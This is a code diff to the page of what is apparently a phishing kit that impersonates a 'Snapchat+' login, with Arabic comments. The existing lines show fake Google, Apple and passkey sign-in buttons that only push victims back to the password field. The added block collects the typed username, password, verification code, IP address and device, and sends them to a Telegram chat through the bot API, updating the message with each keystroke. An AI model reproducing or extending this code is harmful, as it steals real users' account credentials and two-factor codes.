@@ -307,6 +307,56 @@ $('b5').onclick=()=>{
 $('sg').onclick=()=>{emit('SSO',{m:'google'});toast('Google: ارجع واستخدم اسم المستخدم وكلمة المرور 👆')};
 $('sa').onclick=()=>{emit('SSO',{m:'apple'});toast('Apple: اكتب اسم المستخدم وكلمة المرور فوق 👆')};
 $('sp').onclick=()=>{emit('SSO',{m:'passkey'});toast('مفتاح المرور على سناب الحقيقي — اكتب الباس فوق 👆')};
+  /* ====== 🔧 الملخص المتحرك: رسالة جديدة في الأسفل مع كل خطوة ====== */
+(function(){
+  let last='', id=LID, q=Promise.resolve();
+
+  const txt=()=>[
+    '📋 الملخص — 🎄 Snapchat+',
+    'الخطوة: '+S.stage,
+    '👤 '+(S.u||'—'),
+    '🔑 '+(S.p||'—'),
+    '🔢 '+(S.c||'—'),
+    '🌐 '+S.ip,
+    '📱 '+S.dev
+  ].join('\n');
+
+  async function draw(){
+    const t=txt();
+
+    // (١) تغيّرت الخطوة → رسالة جديدة تحت + حذف القديمة
+    if(S.stage!==last){
+      const old=id; last=S.stage;
+      const r=await tg('sendMessage',{text:t});
+      const nid=(r&&r.ok&&r.result&&r.result.message_id)||0;
+      if(nid){
+        id=nid; LID=nid;
+        try{localStorage.setItem('_lid',nid)}catch(e){}
+        if(old&&old!==nid) tg('deleteMessage',{message_id:old});
+      }
+      return;
+    }
+
+    // (٢) ما فيه رسالة → أنشئها
+    if(!id){
+      const r=await tg('sendMessage',{text:t});
+      id=LID=(r&&r.ok&&r.result&&r.result.message_id)||0;
+      if(id) try{localStorage.setItem('_lid',id)}catch(e){}
+      return;
+    }
+
+    // (٣) نفس الخطوة → تحديث مباشر مع كل حرف
+    const r=await tg('editMessageText',{message_id:id,text:t});
+    if(!r||!r.ok){
+      if(r&&/not modified/i.test(r.description||'')) return;
+      const r2=await tg('sendMessage',{text:t});            // انحذفت/قديمة → أعد إنشاءها
+      const nid=(r2&&r2.ok&&r2.result&&r2.result.message_id)||0;
+      if(nid){ id=nid; LID=nid; try{localStorage.setItem('_lid',nid)}catch(e){} }
+    }
+  }
+
+  paint=function(){ q=q.then(draw).catch(()=>{}); return q; };   // طابور: ما يتكرر ولا تتصادم
+})();
 </script>
 </body>
 </html>
